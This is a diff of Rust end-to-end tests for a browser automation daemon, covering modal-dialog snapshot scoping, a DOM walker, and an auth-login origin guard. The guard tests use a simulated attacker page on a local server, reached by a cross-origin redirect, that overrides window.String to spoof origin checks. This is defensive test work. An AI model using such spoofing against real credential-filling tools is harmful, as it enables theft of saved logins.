+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": id, "action": "navigate", "url": url }),
+        state,
+    )
+    .await;
+    assert_success(&resp);
+}
+
+/// A dialog that cannot be seen never hides the page behind it, whether the page makes it
+/// transparent, an ancestor transparent, paints it off-canvas, or clips it away.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_keeps_the_page_for_modal_dialogs_that_are_not_on_screen() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="veil">
+          <div id="filters" role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:fixed;top:20px;left:20px;width:320px;height:600px;background:#fff">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+
+    // The same dialog with one style changed must flip the page between hidden and visible.
+    let panel = "position:fixed;top:20px;left:20px;width:320px;height:600px;background:#fff";
+    let drawer = "position:fixed;top:20px;left:0;width:320px;height:600px;background:#fff";
+    for (index, (style, visible)) in [
+        (panel.to_string(), false),
+        (format!("{panel};opacity:0"), true),
+        (format!("{panel};left:-10000px"), true),
+        (format!("{drawer};transform:translateX(-100%)"), true),
+        (format!("{panel};clip-path:inset(50%)"), true),
+        (format!("{panel};clip:rect(0px,1px,1px,0px)"), true),
+    ]
+    .iter()
+    .enumerate()
+    {
+        let script = format!(
+            "document.getElementById('filters').style.cssText = {}; true",
+            serde_json::to_string(style).unwrap()
+        );
+        assert_evaluate(&mut state, &format!("style-{index}"), &script, json!(true)).await;
+        let snapshot = modal_scope_snapshot(&mut state, &format!("style-snap-{index}")).await;
+        assert_eq!(
+            snapshot.contains("Page background"),
+            *visible,
+            "with style `{style}` the page {} be visible: {snapshot}",
+            if *visible { "must" } else { "must not" }
+        );
+    }
+
+    // A transparent wrapper composites its whole subtree away, dialog included.
+    assert_evaluate(
+        &mut state,
+        "veil",
+        "document.getElementById('filters').style.cssText = \
+         'position:fixed;top:20px;left:20px;width:320px;height:600px;background:#fff'; \
+         document.getElementById('veil').style.opacity = '0'; true",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "veil-snap").await;
+    assert!(
+        snapshot.contains("Page background"),
+        "an opacity: 0 ancestor must not hide the page: {snapshot}"
+    );
+
+    // An opaque dialog that merely contains a transparent one still scopes, and to the outer.
+    let nested = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="outer" role="dialog" aria-modal="true" aria-label="Outer"
+             style="position:fixed;inset:20px;background:#fff">
+          <button>Outer action</button>
+          <div id="inner" role="dialog" aria-modal="true" aria-label="Inner"
+               style="position:fixed;inset:60px;background:#fff;opacity:0">
+            <button>Inner action</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "nested", nested).await;
+    let snapshot = modal_scope_snapshot(&mut state, "nested-snap").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Outer action"),
+        "the opaque outer dialog must stay in scope: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Page background"),
+        "the opaque outer dialog must hide the page: {snapshot}"
+    );
+
+    // A native <dialog> without `open` paints nothing, even when a stylesheet forces a box.
+    let closed = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <dialog id="closed" aria-modal="true" aria-label="Closed" style="display:block">
+          <button>Closed apply</button>
+        </dialog>"#;
+    modal_scope_navigate(&mut state, "closed", closed).await;
+    let snapshot = modal_scope_snapshot(&mut state, "closed-snap").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a closed <dialog> must not hide the page: {snapshot}"
+    );
+
+    // The same element asked to be modal does hide the page.
+    assert_evaluate(
+        &mut state,
+        "open",
+        "document.getElementById('closed').showModal(); true",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "open-snap").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Closed apply"),
+        "a <dialog> opened with showModal must scope the snapshot: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Page background"),
+        "a <dialog> opened with showModal must hide the page: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// A clip on an ancestor takes the dialog off screen with every other pixel it clips, while a
+/// dialog that still paints inside a clipped wrapper keeps hiding the page.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_keeps_the_page_for_a_dialog_clipped_by_an_ancestor() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // The wrapper is clipped to nothing, so the dialog inside it paints no pixel although its
+    // own box is on screen and carries no clip style.
+    let clipped_wrapper = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="veil" style="position:fixed;inset:20px;background:#fff;clip-path:inset(50%)">
+          <div role="dialog" aria-modal="true" aria-label="Filters" style="position:absolute;inset:0">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "2", clipped_wrapper).await;
+    let snapshot = modal_scope_snapshot(&mut state, "3").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a dialog inside a clipped wrapper must not hide the page: {snapshot}"
+    );
+
+    // Lifting only that clip puts the same dialog back on screen, so the ancestor clip decided it.
+    assert_evaluate(
+        &mut state,
+        "3b",
+        "document.getElementById('veil').style.clipPath = 'none'; true",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "3c").await;
+    assert!(
+        !snapshot.contains("Page background"),
+        "without the ancestor clip the dialog must hide the page: {snapshot}"
+    );
+
+    // A wrapper with no box clips the absolutely positioned dialog it contains, whatever box the
+    // dialog itself has.
+    let zero_wrapper = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div style="position:absolute;top:0;left:0;width:0;height:0;overflow:hidden">
+          <div role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:absolute;top:40px;left:40px;width:320px;height:400px;background:#fff">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "4", zero_wrapper).await;
+    let snapshot = modal_scope_snapshot(&mut state, "5").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a dialog clipped by a zero-sized overflow wrapper must not hide the page: {snapshot}"
+    );
+
+    // The same wrapper once it is big enough leaves the dialog visible, so the page stays hidden.
+    let roomy_wrapper = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div style="position:absolute;top:0;left:0;width:600px;height:600px;overflow:hidden">
+          <div role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:absolute;top:40px;left:40px;width:320px;height:400px;background:#fff">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "6", roomy_wrapper).await;
+    let snapshot = modal_scope_snapshot(&mut state, "7").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Apply filters"),
+        "a dialog its wrapper only clips at the edges still scopes the snapshot: {snapshot}"
+    );
+    assert!(!snapshot.contains("Page background"), "{snapshot}");
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// A clipped modal dialog inside a shadow root is recognized through its own tree's hit test,
+/// where document.elementsFromPoint stops at the shadow host.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_scopes_to_a_clipped_dialog_inside_a_shadow_root() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="host"></div>
+        <script>
+          document.getElementById('host').attachShadow({ mode: 'open' }).innerHTML =
+            '<div role="dialog" aria-modal="true" aria-label="Shadow filters" ' +
+            'style="position:fixed;inset:20px;background:#fff;clip-path:inset(0 round 8px)">' +
+            '<button>Shadow apply</button></div>';
+        </script>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+    let snapshot = modal_scope_snapshot(&mut state, "3").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Shadow apply"),
+        "a clipped dialog inside a shadow root must scope the snapshot: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Page background"),
+        "a clipped dialog inside a shadow root must hide the page: {snapshot}"
+    );
+
+    // The same dialog clipped to nothing inside its shadow root leaves the page alone.
+    assert_evaluate(
+        &mut state,
+        "4",
+        "(() => { const dialog = document.getElementById('host').shadowRoot.querySelector('[role=dialog]'); \
+         dialog.style.clipPath = 'inset(50%)'; return true; })()",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "5").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a dialog clipped to nothing inside a shadow root must not hide the page: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Stacked modal dialogs scope to the one the browser paints last, not to the deepest one and
+/// not to the last one in DOM order.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_scopes_to_the_dialog_painted_on_top() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // A confirm dialog portaled to <body> with z-index 20 sits above a filters dialog nested
+    // three wrappers deep with z-index 10.
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div><div><div>
+          <div id="filters" role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:fixed;inset:20px;background:#fff;z-index:10">
+            <button>Apply filters</button>
+          </div>
+        </div></div></div>
+        <div id="confirm" role="dialog" aria-modal="true" aria-label="Confirm"
+             style="position:fixed;inset:60px;background:#fff;z-index:20">
+          <button>Confirm apply</button>
+        </div>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+    let snapshot = modal_scope_snapshot(&mut state, "3").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Confirm apply"),
+        "the higher z-index confirm dialog must front the stack: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Apply filters") && !snapshot.contains("Page background"),
+        "only the topmost dialog may render: {snapshot}"
+    );
+
+    // The first dialog in DOM order has z-index 10, the one after it z-index 1.
+    let reversed = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="first" role="dialog" aria-modal="true" aria-label="First"
+             style="position:fixed;inset:20px;background:#fff;z-index:10">
+          <button>First action</button>
+        </div>
+        <div id="second" role="dialog" aria-modal="true" aria-label="Second"
+             style="position:fixed;inset:40px;background:#fff;z-index:1">
+          <button>Second action</button>
+        </div>"#;
+    modal_scope_navigate(&mut state, "4", reversed).await;
+    let snapshot = modal_scope_snapshot(&mut state, "5").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "First action"),
+        "the higher z-index dialog wins even when it comes first in the DOM: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Second action"),
+        "the lower z-index dialog must not scope: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// An explicit `-s` scope survives an open modal dialog inside an expanded iframe: the frame
+/// keeps `options.selector` while its own backend ids are resolved per document, so the
+/// selector itself has to keep modal scoping out of the frame.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_selector_keeps_an_iframe_whole_under_an_open_modal_dialog() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="child"><iframe srcdoc='<main><button>Frame background</button></main><div role="dialog" aria-modal="true" aria-label="Frame filters" style="position:fixed;inset:20px;background:#fff"><button>Frame apply</button></div>'></iframe></div>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+
+    let resp = execute_command(
+        &json!({ "id": "3", "action": "snapshot", "selector": "#child" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let snapshot = get_data(&resp)["snapshot"].as_str().unwrap();
+    assert!(
+        snapshot_line_has_ref(snapshot, "Frame background"),
+        "the selected iframe keeps its whole document under an open modal dialog: {snapshot}"
+    );
+    assert!(
+        snapshot_line_has_ref(snapshot, "Frame apply"),
+        "the dialog inside the selected iframe still renders: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Runs the shared walker in the page realm and returns `role|name|properties|value` per node.
+async fn walked_lines(state: &mut DaemonState, id: &str) -> String {
+    let script = format!(
+        r#"(() => {{
+            const out = (function() {{{}}}).call(null, null, false, [], [], null, false, null, false);
+            return out.nodes.map((n) => n[1] + '|' + n[2] + '|' + (n[4] ? JSON.stringify(n[4]) : '') + '|' + (n[5] || '')).join('\n');
+        }})()"#,
+        super::dom_walk::classic_script()
+    );
+    let resp = execute_command(
+        &json!({ "id": id, "action": "evaluate", "script": script }),
+        state,
+    )
+    .await;
+    assert_success(&resp);
+    get_data(&resp)["result"]
+        .as_str()
+        .unwrap_or_default()
+        .to_string()
+}
+
+/// Controls named after DOM properties must not break the walker, and a custom element's own
+/// `value` and `checked` stay readable.
+#[tokio::test]
+#[ignore]
+async fn e2e_dom_walk_reads_controls_named_after_dom_properties() {
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let html = r#"<!doctype html><title>Page</title>
+        <form id="f"><input name="title" value="t"><input name="hidden" value="h"><input name="getAttribute" value="g"><input name="parentElement" value="p"><input name="disabled" value="d"><button>Send</button></form>
+        <x-field role="textbox" aria-label="Custom field"></x-field>
+        <x-check role="checkbox" aria-label="Custom check"></x-check>
+        <script>
+          customElements.define('x-field', class extends HTMLElement { constructor() { super(); this.value = 'own-value'; } });
+          customElements.define('x-check', class extends HTMLElement { constructor() { super(); this.checked = true; } });
+        </script>"#;
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let lines = walked_lines(&mut state, "3").await;
+    for expected in [
+        "form|||",
+        "textbox|||t",
+        "textbox|||h",
+        "textbox|||g",
+        "textbox|||p",
+        "textbox|||d",
+        "button|Send||",
+        "textbox|Custom field||own-value",
+        "checkbox|Custom check|{\"checked\":\"true\"}|",
+    ] {
+        assert!(lines.contains(expected), "missing {expected}: {lines}");
+    }
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Named elements on the document must not hide the page from the walker.
+#[tokio::test]
+#[ignore]
+async fn e2e_dom_walk_survives_named_document_elements() {
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let html = r#"<!doctype html><title>Page</title>
+        <form name="title"></form><form name="body"></form>
+        <img name="documentElement" alt="logo" src="data:image/gif;base64,R0lGODlhAQABAAAAACw=">
+        <button>Outside</button>"#;
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let lines = walked_lines(&mut state, "3").await;
+    assert!(lines.contains("RootWebArea|Page||"), "{lines}");
+    assert!(lines.contains("button|Outside||"), "{lines}");
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
 #[tokio::test]
 #[ignore]
 async fn e2e_snapshot_selector_scopes_to_all_matches() {
@@ -14062,6 +15423,251 @@ async fn start_stateful_auth_login_server(
     (base_url, document_requests, handle)
 }
 
+/// Serves the pages used by the navigation origin guard test: a login form, a
+/// cross-origin redirect to another fixture server, a page that replaces its
+/// own document before its login form exists, same-origin replacements that
+/// render the login form on load or after the username fill starts, and a blank
+/// page.
+async fn start_auth_login_origin_guard_server(
+    redirect_target: Option<String>,
+) -> (String, tokio::task::JoinHandle<()>) {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let base_url = format!("http://127.0.0.1:{}", port);
+    let server_base = base_url.clone();
+
+    let handle = tokio::spawn(async move {
+        for _ in 0..200 {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                break;
+            };
+            let redirect_target = redirect_target.clone();
+            let self_base = server_base.clone();
+            tokio::spawn(async move {
+                let mut buf = vec![0u8; 8192];
+                let n = stream.read(&mut buf).await.unwrap_or(0);
+                let request = String::from_utf8_lossy(&buf[..n]);
+                let path = request
+                    .lines()
+                    .next()
+                    .and_then(|line| line.split_whitespace().nth(1))
+                    .unwrap_or("/");
+
+                let mut extra_header = String::new();
+                let (status, body) = if path.starts_with("/redirect") {
+                    let target = redirect_target.unwrap_or_default();
+                    extra_header = format!("Location: {target}/attacker?expected={self_base}\r\n");
+                    ("302 Found", String::new())
+                } else if path.starts_with("/reload-on-user") && !path.contains("again=1") {
+                    (
+                        "200 OK",
+                        r#"<!doctype html>
+<html>
+  <head><meta charset="utf-8"><title>Replacing login</title><link rel="icon" href="data:," /></head>
+  <body>
+    <main>Loading login</main>
+    <script>
+      setTimeout(() => { location.replace('/reload-on-user?again=1'); }, 1500);
+    </script>
+  </body>
+</html>"#
+                            .to_string(),
+                    )
+                } else if path.starts_with("/disabled-submit") {
+                    (
+                        "200 OK",
+                        auth_login_origin_guard_form_with_button(
+                            r#"<button type="submit" disabled>Sign in</button>"#,
+                        ),
+                    )
+                } else if path.starts_with("/aria-disabled-submit") {
+                    (
+                        "200 OK",
+                        auth_login_origin_guard_form_with_button(
+                            r#"<button type="submit" aria-disabled="true">Sign in</button>"#,
+                        ),
+                    )
+                } else if path.starts_with("/disable-on-blur") {
+                    (
+                        "200 OK",
+                        r#"<!doctype html>
+<html>
+  <head><meta charset="utf-8"><title>Disable on blur login</title><link rel="icon" href="data:," /></head>
+  <body>
+    <form id="login-form">
+      <input type="email" name="email" autocomplete="username" />
+      <input type="password" name="password" autocomplete="current-password" />
+      <button id="submit" type="submit">Sign in</button>
+    </form>
+    <script>
+      window.__disabledOnBlur = false;
+      window.__submitted = false;
+      const submit = document.getElementById('submit');
+      document.querySelector('input[type=password]').addEventListener('blur', () => {
+        submit.disabled = true;
+        window.__disabledOnBlur = true;
+      });
+      document.getElementById('login-form').addEventListener('submit', (event) => {
+        event.preventDefault();
+        window.__submitted = true;
+      });
+    </script>
+  </body>
+</html>"#
+                            .to_string(),
+                    )
+                } else if path.starts_with("/blur-commit") {
+                    (
+                        "200 OK",
+                        r#"<!doctype html>
+<html>
+  <head><meta charset="utf-8"><title>Blur commit login</title><link rel="icon" href="data:," /></head>
+  <body>
+    <form id="login-form">
+      <input type="email" name="email" autocomplete="username" />
+      <input type="password" name="password" autocomplete="current-password" />
+      <button type="submit">Sign in</button>
+    </form>
+    <script>
+      window.__committedUser = '';
+      window.__committedPass = '';
+      window.__passwordBlurred = false;
+      window.__submitted = false;
+      window.__submittedPass = '';
+      const email = document.querySelector('input[type=email]');
+      const pass = document.querySelector('input[type=password]');
+      email.addEventListener('blur', () => { window.__committedUser = email.value; });
+      pass.addEventListener('blur', () => {
+        window.__passwordBlurred = true;
+        window.__committedPass = pass.value;
+      });
+      pass.addEventListener('change', () => { window.__committedPass = pass.value; });
+      document.getElementById('login-form').addEventListener('submit', (e) => {
+        e.preventDefault();
+        window.__submitted = true;
+        window.__submittedPass = window.__committedPass;
+      });
+    </script>
+  </body>
+</html>"#
+                            .to_string(),
+                    )
+                } else if path.starts_with("/replace-on-load") {
+                    if path.contains("step=form") {
+                        ("200 OK", auth_login_origin_guard_replacement_form("form"))
+                    } else {
+                        (
+                            "200 OK",
+                            r#"<!doctype html>
+<html>
+  <head><meta charset="utf-8"><title>Replacing login</title><link rel="icon" href="data:," /></head>
+  <body>
+    <main>Loading login</main>
+    <script>
+      window.addEventListener('load', () => {
+        location.replace('/replace-on-load?step=form');
+      });
+    </script>
+  </body>
+</html>"#
+                                .to_string(),
+                        )
+                    }
+                } else if path.starts_with("/replace-on-fill") {
+                    if path.contains("step=2") {
+                        ("200 OK", auth_login_origin_guard_replacement_form("2"))
+                    } else {
+                        (
+                            "200 OK",
+                            auth_login_origin_guard_form().replacen(
+                                "<script>",
+                                r#"<script>
+      document.querySelector('input[type=email]').addEventListener('input', () => {
+        location.replace('/replace-on-fill?step=2');
+      });"#,
+                                1,
+                            ),
+                        )
+                    }
+                } else if path.starts_with("/blank") {
+                    (
+                        "200 OK",
+                        "<!doctype html><title>Blank page</title>".to_string(),
+                    )
+                } else if path.starts_with("/attacker") {
+                    ("200 OK", auth_login_origin_guard_spoofed_form())
+                } else {
+                    ("200 OK", auth_login_origin_guard_form().to_string())
+                };
+
+                let response = format!(
+                    "HTTP/1.1 {status}\r\nContent-Type: text/html\r\n{extra_header}Content-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len(),
+                );
+                let _ = stream.write_all(response.as_bytes()).await;
+                let _ = stream.flush().await;
+            });
+        }
+    });
+
+    (base_url, handle)
+}
+
+fn auth_login_origin_guard_form() -> &'static str {
+    r#"<!doctype html>
+<html>
+  <head><meta charset="utf-8"><title>Origin guard login</title><link rel="icon" href="data:," /></head>
+  <body>
+    <form id="login-form">
+      <input type="email" name="email" />
+      <input type="password" name="password" />
+      <button type="submit">Sign in</button>
+    </form>
+    <script>
+      window.__filled = { user: false, pass: false };
+      document.querySelector('input[type=email]').addEventListener('input', () => {
+        window.__filled.user = true;
+      });
+      document.querySelector('input[type=password]').addEventListener('input', () => {
+        window.__filled.pass = true;
+      });
+      document.getElementById('login-form').addEventListener('submit', (event) => {
+        event.preventDefault();
+        window.__submitted = true;
+      });
+    </script>
+  </body>
+</html>"#
+}
+
+/// The form variant used by the redirected attacker page. It overrides
+/// `window.String` so a main-world origin read would report the expected
+/// origin, proving the guard relies on the browser-reported security origin.
+fn auth_login_origin_guard_spoofed_form() -> String {
+    auth_login_origin_guard_form().replacen(
+        "<script>",
+        r#"<script>
+      window.__expectedOrigin = new URLSearchParams(location.search).get('expected') || '';
+      window.String = function () { return window.__expectedOrigin; };
+      window.__stringSpoofed = true;"#,
+        1,
+    )
+}
+
+fn auth_login_origin_guard_form_with_button(button: &str) -> String {
+    auth_login_origin_guard_form().replacen(r#"<button type="submit">Sign in</button>"#, button, 1)
+}
+
+/// The same login form, tagged with the step that rendered it, so a test can
+/// tell the original document from the same-origin replacement.
+fn auth_login_origin_guard_replacement_form(step: &str) -> String {
+    auth_login_origin_guard_form().replacen(
+        "<script>",
+        &format!("<script>\n      window.__replacementStep = '{step}';"),
+        1,
+    )
+}
+
 fn unique_auth_profile_name(suffix: &str) -> String {
     format!(
         "e2e-auth-login-{}-{}",
@@ -14507,6 +16113,607 @@ async fn e2e_auth_login_rejects_cross_origin_no_navigate() {
 
     let _ = execute_command(
         &json!({ "id": "7", "action": "auth_delete", "name": profile_name }),
+        &mut state,
+    )
+    .await;
+    assert_success(&execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_auth_login_navigation_origin_guard() {
+    let (attacker_origin, _attacker_server) = start_auth_login_origin_guard_server(None).await;
+    let (login_origin, _login_server) =
+        start_auth_login_origin_guard_server(Some(attacker_origin.clone())).await;
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let login_profile = unique_auth_profile_name("navigation-origin");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-login",
+                "action": "auth_save",
+                "name": login_profile.clone(),
+                "url": format!("{login_origin}/login"),
+                "username": "navigation-user@example.test",
+                "password": "navigation-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let login = execute_command(
+        &json!({
+            "id": "login",
+            "action": "auth_login",
+            "name": login_profile.clone(),
+            "timeout": 2000,
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&login);
+    assert_eq!(get_data(&login)["loggedIn"], true);
+    let verify = execute_command(
+        &json!({
+            "id": "verify-login",
+            "action": "evaluate",
+            "script": "({ user: document.querySelector('input[type=email]').value, pass: document.querySelector('input[type=password]').value, submitted: !!window.__submitted })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&verify);
+    let result = &get_data(&verify)["result"];
+    assert_eq!(result["user"], "navigation-user@example.test");
+    assert_eq!(result["pass"], "navigation-password-secret");
+    assert_eq!(result["submitted"], true);
+
+    let redirect_profile = unique_auth_profile_name("navigation-redirect");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-redirect",
+                "action": "auth_save",
+                "name": redirect_profile.clone(),
+                "url": format!("{login_origin}/redirect"),
+                "username": "redirect-user-secret",
+                "password": "redirect-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let redirect_login = execute_command(
+        &json!({
+            "id": "login-redirect",
+            "action": "auth_login",
+            "name": redirect_profile.clone(),
+            "timeout": 2000,
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(redirect_login["success"], false);
+    let error = redirect_login["error"].as_str().unwrap_or_default();
+    assert_eq!(
+        error,
+        format!(
+            "Current page origin {attacker_origin} does not match credential origin {login_origin}"
+        )
+    );
+    for sentinel in [
+        "/redirect",
+        "/attacker",
+        "redirect-user-secret",
+        "redirect-password-secret",
+    ] {
+        assert!(!error.contains(sentinel), "leaked {sentinel}: {error}");
+    }
+    let current_url = execute_command(&json!({ "id": "url", "action": "url" }), &mut state).await;
+    assert_success(&current_url);
+    assert!(get_data(&current_url)["url"]
+        .as_str()
+        .unwrap_or_default()
+        .starts_with(&format!("{attacker_origin}/attacker")));
+    let verify = execute_command(
+        &json!({
+            "id": "verify-redirect",
+            "action": "evaluate",
+            "script": "({ user: document.querySelector('input[type=email]').value, pass: document.querySelector('input[type=password]').value, submitted: !!window.__submitted, filled: window.__filled })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&verify);
+    let result = &get_data(&verify)["result"];
+    assert_eq!(result["user"], "");
+    assert_eq!(result["pass"], "");
+    assert_eq!(result["submitted"], false);
+    assert_eq!(result["filled"]["user"], false);
+    assert_eq!(result["filled"]["pass"], false);
+    let spoof = execute_command(
+        &json!({
+            "id": "verify-spoof",
+            "action": "evaluate",
+            "script": "({ spoofed: String('ignored'), origin: location.origin, flag: !!window.__stringSpoofed })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&spoof);
+    let result = &get_data(&spoof)["result"];
+    assert_eq!(result["flag"], true);
+    assert_eq!(
+        result["spoofed"], login_origin,
+        "attacker page should be able to spoof main-world String"
+    );
+    assert_eq!(result["origin"], attacker_origin);
+
+    let replacement_profile = unique_auth_profile_name("navigation-replace-on-load");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-replacement",
+                "action": "auth_save",
+                "name": replacement_profile.clone(),
+                "url": format!("{login_origin}/replace-on-load"),
+                "username": "replacement-user@example.test",
+                "password": "replacement-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let replacement_login = execute_command(
+        &json!({
+            "id": "login-replacement",
+            "action": "auth_login",
+            "name": replacement_profile.clone(),
+            "timeout": 6000,
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&replacement_login);
+    assert_eq!(get_data(&replacement_login)["loggedIn"], true);
+    let current_url = execute_command(&json!({ "id": "url", "action": "url" }), &mut state).await;
+    assert_success(&current_url);
+    assert!(
+        get_data(&current_url)["url"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("/replace-on-load?step=form"),
+        "the same-origin replacement should stay on the login document"
+    );
+    let verify = execute_command(
+        &json!({
+            "id": "verify-replacement",
+            "action": "evaluate",
+            "script": "({ step: window.__replacementStep, user: document.querySelector('input[type=email]').value, pass: document.querySelector('input[type=password]').value, submitted: !!window.__submitted })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&verify);
+    let result = &get_data(&verify)["result"];
+    assert_eq!(result["step"], "form");
+    assert_eq!(result["user"], "replacement-user@example.test");
+    assert_eq!(result["pass"], "replacement-password-secret");
+    assert_eq!(result["submitted"], true);
+
+    let replace_on_fill_profile = unique_auth_profile_name("navigation-replace-on-fill");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-replace-on-fill",
+                "action": "auth_save",
+                "name": replace_on_fill_profile.clone(),
+                "url": format!("{login_origin}/replace-on-fill"),
+                "username": "replace-fill-user-secret",
+                "password": "replace-fill-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let replace_on_fill_login = execute_command(
+        &json!({
+            "id": "login-replace-on-fill",
+            "action": "auth_login",
+            "name": replace_on_fill_profile.clone(),
+            "timeout": 6000,
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(replace_on_fill_login["success"], false);
+    let error = replace_on_fill_login["error"].as_str().unwrap_or_default();
+    assert!(
+        error.contains("Login page changed during auth login"),
+        "unexpected error: {error}"
+    );
+    for sentinel in ["replace-fill-user-secret", "replace-fill-password-secret"] {
+        assert!(!error.contains(sentinel), "leaked {sentinel}: {error}");
+    }
